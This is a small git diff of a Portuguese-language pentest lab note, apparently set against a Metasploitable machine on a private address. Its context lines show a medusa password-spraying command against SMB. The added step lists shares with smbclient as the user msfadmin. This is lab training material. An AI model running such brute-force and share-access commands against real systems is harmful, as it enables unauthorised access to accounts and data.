@@ -47,3 +47,7 @@ utilizar o comando medusa no console para achar o login e senha de acesso
 **medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50**
 
 
+utilizar o comando no console do terminal do kali linux para acessar com o smbclient
+**smbclient -L //192.168.56.102 -U msfadmin**
+
+
